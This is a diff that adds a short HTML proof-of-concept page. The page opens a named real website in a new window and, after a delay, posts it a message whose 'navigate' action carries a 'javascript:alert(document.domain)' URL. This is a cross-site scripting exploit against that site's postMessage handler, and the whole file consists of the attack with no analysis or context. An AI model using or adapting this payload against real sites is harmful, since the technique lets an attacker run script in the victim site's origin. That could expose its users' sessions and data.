@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+var w = window.open('https://bm.stc.com.sa/jsp/ge/ge01.jsp');
+setTimeout(function() {
+    w.postMessage({
+        action: "navigate",
+        url: "javascript:alert(document.domain)"
+    }, "*");
+}, 5000);
+</script>
+</body>
+</html>
